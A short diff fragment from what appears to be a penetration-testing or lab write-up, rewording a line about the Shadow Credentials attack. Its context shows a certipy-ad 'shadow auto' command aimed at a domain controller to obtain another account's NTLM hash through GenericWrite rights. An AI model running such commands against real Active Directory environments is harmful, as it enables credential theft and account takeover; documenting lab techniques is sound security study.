@@ -1004,7 +1004,7 @@ Session completed
 
 ### Shadow Credentials
 
-* Using this we can `NTLM` hash of the account which we have `generic write` permission over
+* Using this attack we can get `NTLM` hash of the account which we have `generic write` permission over
 
 ```
 certipy-ad shadow auto -u jtrueblood -p <REDACTED> -account bbrown -dc-ip 10.1.25.167
